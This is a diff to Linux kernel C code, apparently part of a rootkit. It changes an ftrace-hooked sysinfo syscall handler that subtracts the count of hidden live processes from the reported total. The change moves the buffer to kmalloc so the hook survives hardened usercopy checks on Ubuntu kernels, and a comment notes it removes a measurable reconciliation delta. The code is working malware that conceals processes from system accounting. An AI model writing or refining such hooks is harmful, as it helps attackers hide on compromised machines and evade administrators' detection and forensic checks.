@@ -206,20 +206,31 @@ static notrace asmlinkage long hook_sysinfo(const struct pt_regs *regs)
         return ret;
 
     {
-        struct sysinfo kinfo;
-        if (copy_from_user(&kinfo, user_info, sizeof(kinfo)) != 0)
-            return ret;
+        /* HARDENED_USERCOPY (Ubuntu 5.4/5.15): stack buffers passed to
+         * copy_to_user/copy_from_user in ftrace-hooked functions fail
+         * the frame-based object-size check. Use kmalloc'd memory. */
+        struct sysinfo *kinfo = kmalloc(sizeof(*kinfo), GFP_KERNEL);
+        if (!kinfo)
+            return -ENOMEM;
+        if (copy_from_user(kinfo, user_info, sizeof(*kinfo)) != 0) {
+            kfree(kinfo);
+            return -EFAULT;
+        }
 
         {
             /* U6 fix: subtract only PIDs that are still alive — the
              * arrays retain dead entries, raw counts over-report and
              * leave a reconciliation delta (measured 128 in §10) */
             int hidden_nr = hidden_live_count();
-            if (hidden_nr > 0 && (int)kinfo.procs > hidden_nr)
-                kinfo.procs -= hidden_nr;
+            if (hidden_nr > 0 && (int)kinfo->procs > hidden_nr)
+                kinfo->procs -= hidden_nr;
         }
 
-        copy_to_user(user_info, &kinfo, sizeof(kinfo));
+        if (copy_to_user(user_info, kinfo, sizeof(*kinfo)) != 0) {
+            kfree(kinfo);
+            return -EFAULT;
+        }
+        kfree(kinfo);
     }
 
     return ret;
